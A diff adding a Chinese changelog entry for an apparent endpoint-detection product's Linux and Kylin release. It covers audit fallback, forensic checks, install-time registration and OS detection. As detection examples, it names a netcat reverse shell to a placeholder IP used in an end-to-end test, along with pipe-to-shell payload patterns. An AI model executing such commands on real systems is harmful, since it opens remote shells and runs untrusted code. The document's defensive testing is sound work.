@@ -2,6 +2,111 @@
 
 版本号规则：`v2.x.y`，功能迭代升次版本号，问题修复升修订号；提交信息与本节保持一致。
 
+## v2.17.1（2026-12-21）Linux / 麒麟终端系统性改造：无桌面适配 · 采集补全 · 取证语义 · 安装期登记
+
+> 版本号说明：USB 归并的迁移脚本已占用 `sql/v2.17.0_usb_merge.sql`（随 v2.16.2 提交），
+> 为避免同号两义，本轮取 `v2.17.1`。
+
+出发点是四个必须一次性想清的问题：没有桌面系统的服务器上「弹窗」怎么办；Linux 探针的功能是否真的
+都可用、数据能否采全；Linux 没有注册表，服务与 crontab 这套架构差异要不要适配；麒麟要不要单独适配。
+
+结论是：**弹窗类处置在 Linux 上不应存在**（无桌面时弹窗只会阻塞或被丢弃），改为「能力如实声明 + 降级可观测」；
+采集与取证必须按 Linux 的排查面重做，不能把 Windows 的维度照搬；麒麟必须单独识别，
+因为它是本地交付的主要目标系统。
+
+**一、命令审计改为自适应，绝不修改系统审计配置**
+
+这是本轮唯一涉及系统层行为的决策，取向是「不越权」。
+
+- 删除原 `ensureAuditRules()`：它会写 `/etc/audit/rules.d/60-xdr.rules` 并调 `augenrules`/`auditctl`。
+  三个理由：① 客户生产机改审计配置属变更，需走审批，探针静默改等于越权；
+  ② 已有审计规则的机器上再叠一条 `execve` 会放大日志量，可能打满磁盘；
+  ③ 加固过的系统 auditd 处于 immutable 模式（`-e 2`），写入必然失败并留噪声日志。
+- 改为 `detectAuditSupport()` **只读探测**，区分三种情况分别给出原因：
+  文件不存在 / 存在但不可读（非 root）/ 存在但为空（规则未命中）。
+  「不可读」不能算可用——否则前端显示「已启用命令审计」而实际一条都读不到，比明确降级更误导。
+- 无 auditd 时降级为 `ScanProcOnce()`：按 `command_interval`（默认 10s）轮询 `/proc/<pid>/cmdline`。
+  这是**唯一**能在无审计机器上看到「进程带了什么参数」的办法——`ps`/`netstat` 只给进程名，
+  而恶意行为几乎都藏在参数里（`python -c`、`base64 -d | sh`、`curl x | bash`）。
+  局限如实承认：只在进程存活期间可见，短命进程会漏，这正是降级的代价。
+- 降级状态与原因随心跳上报（`commandAudit.{mode,available,degradedReason,active}`），
+  并**同时**并入取证报告的 `summary.degraded`，由前端渲染成「本次排查的能力缺口」卡片。
+
+> 端到端实测（bare alpine，无 auditd）：注入 `nc 198.51.100.9 4444 -e /bin/sh`，
+> 探针 6 秒内产出 `LINUX_PROC` 来源告警，规则命中 `LINUX-REVERSE-SHELL` / CRITICAL，
+> 命令行完整、pid 正确。心跳 `active` 为 `proc`，取证 `degraded` 含 `commandAudit` 原因。
+
+**二、采集补全：把 Linux 真正该看的面补上**
+
+- 进程 `cmdline` 补进资产上报（`runProcess`）。采集器早已读取（`collect_basic.go`），
+  只是组装上报时丢弃了——属「白捡的修复」。缺了它，资产页只能看到 `/usr/bin/python3`，
+  无法区分是业务脚本还是反弹 shell 载荷。截断 500 字符，避免巨型 classpath 顶大上报体积。
+- 新增 Linux 专属取证维度（`forensic_linux.go`），全部并入 `persistence` 字典，
+  不新增前端顶层契约：
+  - `kernelModules`：解析 `/proc/modules`，用 `/lib/modules/<kernel>/modules.dep` 建已知白名单，
+    不在白名单即「可能手工 insmod」；含 diamorphine/knark/adore 等 rootkit 特征。
+    **这是 Windows 侧完全没有对应物的维度**：用户态工具（ps/top）看不到内核态隐藏。
+  - `suidFiles`：只扫 9 个高风险目录，不做全盘 stat；判定「非可信前缀」或「属主非 root」。
+  - `sudoers`：解析 `/etc/sudoers` + `/etc/sudoers.d/*`，识别 `NOPASSWD`、
+    `ALL=(ALL) ALL` 等全权授权，`@includedir` 一类指令行不算生效规则。
+  - `sshConfig`：五项关键配置（PermitRootLogin/PasswordAuthentication/PermitEmptyPasswords/
+    PubkeyAuthentication/Protocol），**未显式声明的也列出来并说明默认值风险**。
+  - `loginFailures`：扫 `auth.log`/`secure`（含轮转），按来源 IP 聚合，≥10 次才报，排除本机。
+- `summary.degraded` 如实上报每项采集缺口。这是「没有异常」与「没采到」的分界线：
+  两者在页面上都是空白，但对研判的意义完全相反。
+
+**三、取证语义映射：不再把 Windows 概念按到 Linux 上**
+
+前端此前在 Linux 报告里显示「关键自启注册表」「WMI 订阅」「PS>」——Linux 上这些概念根本不存在，
+运维第一反应是「这数据是假的」。改为按 `osType` 切换口径：
+
+- 标题与列名：`关键自启注册表 (Registry Autorun)` ↔ `开机自启服务 (systemd Units)`；
+  `WMI 订阅` ↔ `开机脚本/公钥`；提示符 `PS>` ↔ `$`。
+- 新增 Linux 专属「提权面与内核态排查」卡片（5 张表）。
+- 命令历史兼容两种探针返回形态：Windows 回字符串数组，Linux 回 `{cmd,source,isSuspicious}` 对象。
+  早期直接把对象丢进模板会渲染成 `[object Object]`。
+- `persistenceList` 按平台打标签，并只把**可疑项**并入异常列表——正常项有几十条，
+  全量塞进去会把真正的异常淹掉，完整清单在专属卡片里。
+
+**四、终端登记：安装可填、事后可改、探针不覆盖人工修正**
+
+Linux 服务器多由运维批量装机、装完即进机房，事后要求逐台登网页填单位不现实；
+而单位归属直接决定数据权限（非管理员按单位过滤），缺失会让终端在非管理员的列表里「看不见」。
+
+- `install.sh` 支持三种入口，按优先级：① 命令行静默传入（`--unit1=… --user=张三`，
+  适合 Ansible/PXE 后置脚本）；② 安装期交互填写（有 TTY 且未传参时逐个询问，回车跳过）；
+  ③ 服务端事后覆盖。仅在 `[ -t 0 ] && [ -t 1 ]` 时交互，避免 CI 卡死。
+  用 `awk` 按 section 定位替换而非 `sed`，实测 `"网安支队 & 技术组"` 这类值不被 `&`/`|`/`\` 破坏。
+- 资产详情页新增「编辑登记」表单（9 字段），保存后重新拉详情（归属影响列表与侧边栏，只改本地态会不一致）。
+- **服务端双语义**（`saveAssetUser`）：
+  - 探针上报 → `mergeAgentReport` **只补空字段**。否则运维在页面改完、探针一重启就写回旧值，
+    现场表现是「改了没生效」，而这类问题几乎无法从日志看出原因。
+  - 用户修改 → 全量覆盖 + `assertAgentVisible` 数据权限校验，防止二级单位账号把终端「搬」到自己名下。
+  - `username` 是 NOT NULL 列，空值落占位串 `未登记`；其余字段 null → 空串，
+    且清空必须写空串才生效（MyBatis-Plus `updateById` 默认跳过 null）。
+- 网关：`/api/v1/assets/{agentId}/asset-user` **从 `agentOnly` 列表移除**。
+  该路径有两个合法调用方，放在 agentOnly 里会让管理员从页面保存必然 403；
+  但仍受 `agentIdMatchesPath` 约束，探针只能写自己。
+
+**五、麒麟发行版识别加固**
+
+麒麟官方版本号写法带 `V`（`V10`、`V10 SP1`），必须原样保留：剥成 `10` 会与内核版本混淆，
+也过不了按 OS 版本分流的策略/基线匹配。多路兜底读取 `os-release` / `kylin-release` /
+`neokylin-release` / `redhat-release`，覆盖银河麒麟 V10 SP1 标准镜像、V10 服务器版裸文本、
+中标麒麟 NeoKylin、桌面版中文 NAME、内网非标镜像。
+
+**验证记录**
+
+- Go 探针 24 项测试全绿（交叉编译后在 alpine 容器执行，Windows 无法直接 `go test`）。
+- 新增端到端测试 5 项：真实进程 + 真实 `/proc` + 真实 HTTP 上报，断言告警体字段
+  （`rule_id`/`severity`/`mitre`/`pid`/`cmd`），并覆盖误报、去重、自进程排除、能力不谎报。
+- 终端登记双语义 15 项断言全通过（首次插入 / 全量覆盖含清空 / 探针不覆盖人工值 / 探针不能写他人）。
+- 网关鉴权 13 项断言全通过（反射调用真实 `JwtAuthFilter`，不复制规则）。
+- 前端 `vue-tsc --noEmit` 通过；`install.sh` `bash -n` 通过。
+
+**残留**：存量锁 2.3.x 探针没有升级模块，只能重装一次才进自升级通道；
+`AGENT-FEFAE74DE21A406B` 的 IP 被上报成 APIPA `169.254.x.x`（探针取错网卡），属待修缺陷。
+
 ## v2.16.0（2026-12-17）组织级数据权限 + 告警归属补齐 + 概览改监管视角
 
 本轮处理四件事：告警列表缺 IP/单位/责任人、登录态失效判定不生效、全平台数据要按组织层级裁剪、
